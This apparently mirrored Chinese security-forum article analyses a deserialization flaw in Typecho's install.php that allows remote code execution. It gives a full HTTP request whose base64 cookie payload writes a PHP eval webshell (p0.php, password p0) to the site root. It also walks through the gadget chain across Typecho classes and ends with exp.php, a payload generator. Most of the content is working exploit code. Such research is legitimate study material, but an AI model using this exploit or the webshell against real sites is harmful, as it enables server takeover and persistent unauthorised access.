@@ -1,0 +1,337 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Typecho install.php 反序列化导致任意代码执行</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Typecho install.php 反序列化导致任意代码执行</h1>
+
+<div class="meta">
+
+作者：p0sec
+
+<br>
+
+发布时间：2017-10-25 17:11:35
+
+<br>
+
+浏览：29847
+
+&nbsp;&nbsp;
+
+评论：41
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Typecho install.php 反序列化导致任意代码执行</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-10-25 17:11:35</span>
+<span class="meta_comments"><a href="articles-42355.html#comments">41</a></span>
+                        <span class="meta_author"><a href="members-profile-11146.html" title="p0sec" rel="author" class="article-meta-data"><i class="fa fa-user"></i>p0sec</a></span>
+                        <span class="meta_eyes">29847</span>
+                        <span class="meta_thumbs_up">2</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><p>博客链接：<a href="https://www.t00ls.com/link.html?url=http%3A%2F%2Fp0sec.net%2Findex.php%2Farchives%2F114%2F" target="_blank">http://p0sec.net/index.php/archives/114/</a><br>
+作者：p0  </p>
+<h2>0x00 前言</h2>
+<p>听说了这个洞，吓得赶紧去看了一下自己的博客，发现自己当初安装完就把这个文件和install目录删了，看来当初自己安全意识还是可以滴 233  </p>
+<h2>0x01 Payload</h2>
+<pre><code class="language-http">GET /typecho/install.php?finish=1 HTTP/1.1
+Host: 192.168.211.169
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.12; rv:55.0) Gecko/20100101 Firefox/55.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: zh-CN,zh;q=0.8,en-US;q=0.5,en;q=0.3
+Accept-Encoding: gzip, deflate
+Cookie: __typecho_config=YToyOntzOjc6ImFkYXB0ZXIiO086MTI6IlR5cGVjaG9fRmVlZCI6NDp7czoxOToiAFR5cGVjaG9fRmVlZABfdHlwZSI7czo4OiJBVE9NIDEuMCI7czoyMjoiAFR5cGVjaG9fRmVlZABfY2hhcnNldCI7czo1OiJVVEYtOCI7czoxOToiAFR5cGVjaG9fRmVlZABfbGFuZyI7czoyOiJ6aCI7czoyMDoiAFR5cGVjaG9fRmVlZABfaXRlbXMiO2E6MTp7aTowO2E6MTp7czo2OiJhdXRob3IiO086MTU6IlR5cGVjaG9fUmVxdWVzdCI6Mjp7czoyNDoiAFR5cGVjaG9fUmVxdWVzdABfcGFyYW1zIjthOjE6e3M6MTA6InNjcmVlbk5hbWUiO3M6NTc6ImZpbGVfcHV0X2NvbnRlbnRzKCdwMC5waHAnLCAnPD9waHAgQGV2YWwoJF9QT1NUW3AwXSk7Pz4nKSI7fXM6MjQ6IgBUeXBlY2hvX1JlcXVlc3QAX2ZpbHRlciI7YToxOntpOjA7czo2OiJhc3NlcnQiO319fX19czo2OiJwcmVmaXgiO3M6NzoidHlwZWNobyI7fQ==
+Referer:http://192.168.211.169/typecho/install.php
+Connection: close
+Upgrade-Insecure-Requests: 1
+</code></pre>
+<p>便会在网站根目录下生产一句话<code>p0.php</code>，密码<code>p0</code></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1710/17102517070ce3eadc3e444d27.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1710/17102517070ce3eadc3e444d27.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1710/17102517078d8df0152b30d600.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1710/17102517078d8df0152b30d600.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>0x02 反序列化可控点</h2>
+<p>install.php 288-235行</p>
+<pre><code class="language-php">&lt;?php else : ?&gt;
+    &lt;?php
+    $config = unserialize(base64_decode(Typecho_Cookie::get('__typecho_config')));
+    Typecho_Cookie::delete('__typecho_config');
+    $db = new Typecho_Db($config['adapter'], $config['prefix']);
+    $db-&gt;addServer($config, Typecho_Db::READ | Typecho_Db::WRITE);
+    Typecho_Db::set($db);
+?&gt;</code></pre>
+<p>第230行获取cookie中的<code>__typecho_config</code>值base64解码，然后反序列化。想要执行，只需<code>isset($_GET['finish'])</code>并且<code>__typecho_config</code>存在值。</p>
+<p>反序列化后232行把<code>$config['adapter']</code>和<code>$config['prefix']</code>传入<code>Typecho_Db</code>进行实例化。然后调用<code>Typecho_Db</code>的<code>addServer</code>方法，调用<code>Typecho_Config</code>实例化工厂函数对<code>Typecho_Config</code>类进行实例化。</p>
+<h2>0x03 反序列化触发点</h2>
+<p>全局搜索<code>__destruct()</code>和<code>__wakeup()</code>：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1710/17102517073f5a53c000b3a3b2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1710/17102517073f5a53c000b3a3b2.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>只发现了两处<code>__destruct()</code>，跟进去并没发现可利用的地方。</p>
+<p>继续看<code>Typecho_Db</code>类</p>
+<p>构造方法，Db.php 114-135行</p>
+<pre><code class="language-php">public function __construct($adapterName, $prefix = 'typecho_')
+{
+    /** 获取适配器名称 */
+    $this-&gt;_adapterName = $adapterName;
+
+    /** 数据库适配器 */
+    $adapterName = 'Typecho_Db_Adapter_' . $adapterName;
+
+    if (!call_user_func(array($adapterName, 'isAvailable'))) {
+        throw new Typecho_Db_Exception("Adapter {$adapterName} is not available");
+    }
+
+    $this-&gt;_prefix = $prefix;
+
+    /** 初始化内部变量 */
+    $this-&gt;_pool = array();
+    $this-&gt;_connectedPool = array();
+    $this-&gt;_config = array();
+
+    //实例化适配器对象
+    $this-&gt;_adapter = new $adapterName();
+}</code></pre>
+<p>发现第120行对传入的<code>$adapterName</code>进行了字符串的拼接操作。那么如果<code>$adapterName</code>传入的是个实例化对象，就会触发该对象的<code>__toString()</code>魔术方法。</p>
+<p>全局搜索<code>__toString()</code>：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1710/171025170715531e9fb4ff2efe.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1710/171025170715531e9fb4ff2efe.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现三处，跟进，第一个发现并没有可以直接利用的地方。</p>
+<p>跟进<code>Typecho_Query</code>类的<code>__toString()</code>魔术方法，Query.php 488-519行：</p>
+<pre><code class="language-php">public function __toString()
+{
+    switch ($this-&gt;_sqlPreBuild['action']) {
+        case Typecho_Db::SELECT:
+            return $this-&gt;_adapter-&gt;parseSelect($this-&gt;_sqlPreBuild);
+        case Typecho_Db::INSERT:
+            return 'INSERT INTO '
+            . $this-&gt;_sqlPreBuild['table']
+            . '(' . implode(' , ', array_keys($this-&gt;_sqlPreBuild['rows'])) . ')'
+            . ' VALUES '
+            . '(' . implode(' , ', array_values($this-&gt;_sqlPreBuild['rows'])) . ')'
+            . $this-&gt;_sqlPreBuild['limit'];
+        case Typecho_Db::DELETE:
+            return 'DELETE FROM '
+            . $this-&gt;_sqlPreBuild['table']
+            . $this-&gt;_sqlPreBuild['where'];
+        case Typecho_Db::UPDATE:
+            $columns = array();
+            if (isset($this-&gt;_sqlPreBuild['rows'])) {
+                foreach ($this-&gt;_sqlPreBuild['rows'] as $key =&gt; $val) {
+                    $columns[] = "$key = $val";
+                }
+            }
+
+            return 'UPDATE '
+            . $this-&gt;_sqlPreBuild['table']
+            . ' SET ' . implode(' , ', $columns)
+            . $this-&gt;_sqlPreBuild['where'];
+        default:
+            return NULL;
+    }
+}</code></pre>
+<p>第492行<code>$this-&gt;_adapter</code>调用<code>parseSelect()</code>方法，如果该实例化对象在对象上下文中调用不可访问的方法时触发，便会触发<code>__call()</code>魔术方法。</p>
+<p>全局搜索<code>__call()</code>：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1710/17102517070c908dc427234e22.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1710/17102517070c908dc427234e22.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现几处，挨个跟进发现<code>Typecho_Plugin</code>类的<code>__call()</code>魔术方法存在回调函数，Plugin.php 479-494行：</p>
+<pre><code class="language-php">public function __call($component, $args)
+{
+    $component = $this-&gt;_handle . ':' . $component;
+    $last = count($args);
+    $args[$last] = $last &gt; 0 ? $args[0] : false;
+
+    if (isset(self::$_plugins['handles'][$component])) {
+        $args[$last] = NULL;
+        $this-&gt;_signal = true;
+        foreach (self::$_plugins['handles'][$component] as $callback) {
+            $args[$last] = call_user_func_array($callback, $args);
+        }
+    }
+
+    return $args[$last];
+}</code></pre>
+<p><code>$component</code>是调用失败的方法名，<code>$args</code>是调用时的参数。均可控，但是根据上文，<code>$args</code>必须存在<code>array('action'=&gt;'SELECT')</code>，然后加上我们构造的payload，最少是个长度为2的数组，但是483行又给数组加了一个长度，导致<code>$args</code>长度至少为3，那么<code>call_user_func_array()</code>便无法正常执行。所以此路就不通了。</p>
+<p>继续跟进<code>Typecho_Feed</code>类的<code>__toString()</code>魔术方法，Feed.php 340-360行</p>
+<pre><code class="language-php">} else if (self::ATOM1 == $this-&gt;_type) {
+            $result .= '&lt;feed xmlns="http://www.w3.org/2005/Atom"
+xmlns:thr="http://purl.org/syndication/thread/1.0"
+xml:lang="' . $this-&gt;_lang . '"
+xml:base="' . $this-&gt;_baseUrl . '"
+&gt;' . self::EOL;
+
+            $content = '';
+            $lastUpdate = 0;
+
+            foreach ($this-&gt;_items as $item) {
+                $content .= '&lt;entry&gt;' . self::EOL;
+                $content .= '&lt;title type="html"&gt;&lt;![CDATA[' . $item['title'] . ']]&gt;&lt;/title&gt;' . self::EOL;
+                $content .= '&lt;link rel="alternate" type="text/html" href="' . $item['link'] . '" /&gt;' . self::EOL;
+                $content .= '&lt;id&gt;' . $item['link'] . '&lt;/id&gt;' . self::EOL;
+                $content .= '&lt;updated&gt;' . $this-&gt;dateFormat($item['date']) . '&lt;/updated&gt;' . self::EOL;
+                $content .= '&lt;published&gt;' . $this-&gt;dateFormat($item['date']) . '&lt;/published&gt;' . self::EOL;
+                $content .= '&lt;author&gt;
+    &lt;name&gt;' . $item['author']-&gt;screenName . '&lt;/name&gt;
+    &lt;uri&gt;' . $item['author']-&gt;url . '&lt;/uri&gt;
+&lt;/author&gt;' . self::EOL;</code></pre>
+<p>第358行<code>$item['author']</code>调用<code>screenName</code>属性，如果该实例化对象用于从不可访问的属性读取数据，便会触发<code>__get()</code>魔术方法。</p>
+<p>全局搜索<code>__get()</code>：</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1710/1710251707d3227b6cd015a128.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1710/1710251707d3227b6cd015a128.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>发现了几处，最终确定<code>Typecho_Request</code>类存在可利用的地方</p>
+<p><code>__get()</code>魔术方法调用<code>get()</code>方法，Request.php 293-309行：</p>
+<pre><code class="language-php">public function get($key, $default = NULL)
+{
+    switch (true) {
+        case isset($this-&gt;_params[$key]):
+            $value = $this-&gt;_params[$key];
+            break;
+        case isset(self::$_httpParams[$key]):
+            $value = self::$_httpParams[$key];
+            break;
+        default:
+            $value = $default;
+            break;
+    }
+
+    $value = !is_array($value) &amp;&amp; strlen($value) &gt; 0 ? $value : $default;
+    return $this-&gt;_applyFilter($value);
+}</code></pre>
+<p>308行调用<code>_applyFilter()</code>方法，传入的<code>$value</code>是<code>$this-&gt;_params[$key]</code>的值，<code>$key</code>就是<code>screenName</code>。</p>
+<p>跟进<code>_applyFilter()</code>，Request.php 159-171行：</p>
+<pre><code class="language-php">private function _applyFilter($value)
+{
+    if ($this-&gt;_filter) {
+        foreach ($this-&gt;_filter as $filter) {
+            $value = is_array($value) ? array_map($filter, $value) :
+            call_user_func($filter, $value);
+        }
+
+        $this-&gt;_filter = array();
+    }
+
+    return $value;
+}</code></pre>
+<p>第163行<code>array_map</code>和164行<code>call_user_func</code>均可造成任意代码执行。</p>
+<h2>0x04 构造Payload</h2>
+<p>Payload：exp.php</p>
+<pre><code class="language-php">&lt;?php
+
+class Typecho_Feed{
+    private $_type = 'ATOM 1.0';
+    private $_charset = 'UTF-8';
+    private $_lang = 'zh';
+    private $_items = array();
+
+    public function addItem(array $item){
+        $this-&gt;_items[] = $item;
+    }
+}
+
+class Typecho_Request{
+    private $_params = array('screenName'=&gt;'file_put_contents(\'p0.php\', \'&lt;?php @eval($_POST[p0]);?&gt;\')');
+    private $_filter = array('assert');
+}
+
+$payload1 = new Typecho_Feed();
+$payload2 = new Typecho_Request();
+$payload1-&gt;addItem(array('author' =&gt; $payload2));
+$exp = array('adapter' =&gt; $payload1, 'prefix' =&gt; 'typecho');
+echo base64_encode(serialize($exp));</code></pre>
+<p><strong>如有错误请指出</strong></p>
+<p>TCV=0.1</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/11/46_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11146.html"><span>p0sec</span></a><span class="posts">7篇文章</span><span class="posts">214篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
